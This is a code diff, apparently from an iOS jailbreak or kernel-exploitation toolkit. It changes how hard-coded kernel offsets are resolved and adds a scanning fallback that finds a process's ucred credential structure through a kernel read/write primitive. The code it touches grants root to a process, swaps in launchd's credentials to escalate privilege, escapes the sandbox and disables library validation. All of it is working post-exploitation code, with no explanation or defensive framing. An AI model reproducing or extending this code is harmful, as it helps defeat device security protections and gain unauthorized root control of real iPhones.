@@ -3,6 +3,7 @@
 #import "TCProcess.h"
 #import "TCVirtualFS.h"
 #import "TCFastExec.h"
+#import "offsets_24a94425.h"
 #import "duo_milestone.h"
 #import "duo_worker_io.h"
 #import "krw.h"
@@ -53,6 +54,66 @@ static uint64_t TCStripSignedPointer(uint64_t value) {
     if ((value & 0xFFFFFF0000000000ULL) == 0xFFFFFF0000000000ULL)
         return value;
     return TCXPACI(value);
+}
+
+static BOOL TCIsKernelPointer(uint64_t value);
+static uint64_t TCStripSignedPointer(uint64_t value);
+
+static uint32_t TCSandboxProcRoOffset(void) {
+    const KRWDuoRemoteCallOffsets *o = KRWDuoRemoteCallOffsetsForCurrentTarget();
+    return o && o->proc_ro ? o->proc_ro : 0x18;
+}
+
+static uint32_t TCSandboxUcredOffset(void) {
+    const KRWDuoRemoteCallOffsets *o = KRWDuoRemoteCallOffsetsForCurrentTarget();
+    return o && o->proc_ro_ucred ? o->proc_ro_ucred : 0x30;
+}
+
+static BOOL TCLooksLikeSandboxLabel(uint64_t label) {
+    if (!TCIsKernelPointer(label)) return NO;
+    uint64_t sbx = 0;
+    if (![TCKernel.shared read64:label + 0x10 value:&sbx] || !TCIsKernelPointer(sbx))
+        return NO;
+    return YES;
+}
+
+static BOOL TCResolveUcredForProc(uint64_t proc, uint64_t *ucredOut) {
+    uint64_t procRo = 0;
+    if (!proc || ![TCKernel.shared read64:proc + TCSandboxProcRoOffset()
+                                    value:&procRo] ||
+        !TCIsKernelPointer(procRo)) return NO;
+    const uint32_t knownOffset = TCSandboxUcredOffset();
+    uint64_t ucred = 0;
+    if ([TCKernel.shared read64:procRo + knownOffset value:&ucred] &&
+        TCIsKernelPointer(ucred)) {
+        uint64_t label = 0;
+        if ([TCKernel.shared read64:ucred + 0x78 value:&label] &&
+            TCLooksLikeSandboxLabel(TCStripSignedPointer(label))) {
+            if (ucredOut) *ucredOut = ucred;
+            return YES;
+        }
+    }
+    // Layout discovery fallback: scan the proc_ro pointer window for exactly
+    // one ucred candidate whose cr_label points at a valid sandbox label.
+    uint8_t bytes[0x80] = {0};
+    if (![TCKernel.shared readAddress:procRo buffer:bytes size:sizeof(bytes)])
+        return NO;
+    uint64_t found = 0;
+    int matches = 0;
+    for (size_t off = 0x10; off + 8 <= sizeof(bytes); off += 8) {
+        uint64_t raw = 0;
+        memcpy(&raw, bytes + off, sizeof(raw));
+        uint64_t candidate = TCStripSignedPointer(raw);
+        if (!TCIsKernelPointer(candidate)) continue;
+        uint64_t label = 0;
+        if (![TCKernel.shared read64:candidate + 0x78 value:&label]) continue;
+        if (!TCLooksLikeSandboxLabel(TCStripSignedPointer(label))) continue;
+        found = candidate;
+        matches++;
+    }
+    if (matches != 1 || !found) return NO;
+    if (ucredOut) *ucredOut = found;
+    return YES;
 }
 
 static BOOL TCIsKernelPointer(uint64_t value) {
@@ -253,14 +314,12 @@ BOOL TCSandboxGrantRootAccessToProc(uint64_t procAddress, NSError **error) {
         return NO;
     }
     uint64_t procRo = 0, ucred = 0, labelRaw = 0;
-    if (!TCReadBuffer(procAddress + 0x18, &procRo, sizeof(procRo)) ||
+    if (!TCReadBuffer(procAddress + TCSandboxProcRoOffset(), &procRo, sizeof(procRo)) ||
         !TCIsKernelPointer(procRo)) {
         if (error) *error = TCSandboxError(11, @"invalid proc_ro pointer");
         return NO;
     }
-    // iPhone14,2 / 24A446 proc_ro->p_ucred = +0x30.
-    if (!TCReadBuffer(procRo + 0x30, &ucred, sizeof(ucred)) ||
-        !TCIsKernelPointer(ucred)) {
+    if (!TCResolveUcredForProc(procAddress, &ucred)) {
         if (error) *error = TCSandboxError(12, @"invalid ucred pointer");
         return NO;
     }
@@ -373,16 +432,16 @@ static BOOL TCAdvancedExecTryBorrowLaunchdUcred(NSError **error) {
         return NO;
     }
     uint64_t selfRo = 0, launchdRo = 0;
-    if (!TCReadBuffer(selfProc + 0x18, &selfRo, sizeof(selfRo)) ||
-        !TCReadBuffer(launchdProc + 0x18, &launchdRo, sizeof(launchdRo)) ||
+    if (!TCReadBuffer(selfProc + TCSandboxProcRoOffset(), &selfRo, sizeof(selfRo)) ||
+        !TCReadBuffer(launchdProc + TCSandboxProcRoOffset(), &launchdRo, sizeof(launchdRo)) ||
         !TCIsKernelPointer(selfRo) || !TCIsKernelPointer(launchdRo)) {
         if (error) *error = TCSandboxError(63, @"invalid proc_ro for launchd borrow");
         return NO;
     }
-    const uint64_t slot = selfRo + 0x30;
+    const uint64_t slot = selfRo + TCSandboxUcredOffset();
     uint64_t currentCred = 0, launchdCred = 0;
-    if (!TCReadBuffer(slot, &currentCred, sizeof(currentCred)) ||
-        !TCReadBuffer(launchdRo + 0x30, &launchdCred, sizeof(launchdCred)) ||
+    if (!TCResolveUcredForProc(selfProc, &currentCred) ||
+        !TCResolveUcredForProc(launchdProc, &launchdCred) ||
         !TCIsKernelPointer(currentCred) || !TCIsKernelPointer(launchdCred)) {
         if (error) *error = TCSandboxError(64, @"invalid ucred pointers for launchd borrow");
         return NO;
@@ -431,13 +490,13 @@ static BOOL TCAdvancedExecTrySelfUcredBlock(NSError **error) {
         return NO;
     }
     uint64_t procRo = 0, ucred = 0;
-    if (!TCReadBuffer(selfProc.procAddress + 0x18, &procRo, sizeof(procRo)) ||
+    if (!TCReadBuffer(selfProc.procAddress + TCSandboxProcRoOffset(),
+                      &procRo, sizeof(procRo)) ||
         !TCIsKernelPointer(procRo)) {
         if (error) *error = TCSandboxError(62, @"invalid proc_ro for root escalation");
         return NO;
     }
-    if (!TCReadBuffer(procRo + 0x30, &ucred, sizeof(ucred)) ||
-        !TCIsKernelPointer(ucred)) {
+    if (!TCResolveUcredForProc(selfProc.procAddress, &ucred)) {
         if (error) *error = TCSandboxError(63, @"invalid ucred for root escalation");
         return NO;
     }
@@ -567,7 +626,7 @@ BOOL TCDisableLibraryValidation(pid_t pid, uint64_t procAddress, NSError **error
     uint32_t status = 0;
     BOOL haveStatus = csops(pid, TC_CS_OPS_STATUS, &status, sizeof(status)) == 0;
     uint64_t procRo = 0;
-    if (!TCReadBuffer(procAddress + 0x18, &procRo, sizeof(procRo)) ||
+    if (!TCReadBuffer(procAddress + TCSandboxProcRoOffset(), &procRo, sizeof(procRo)) ||
         !TCIsKernelPointer(procRo)) {
         if (error) *error = TCSandboxError(32, @"invalid proc_ro for CS flags");
         return NO;
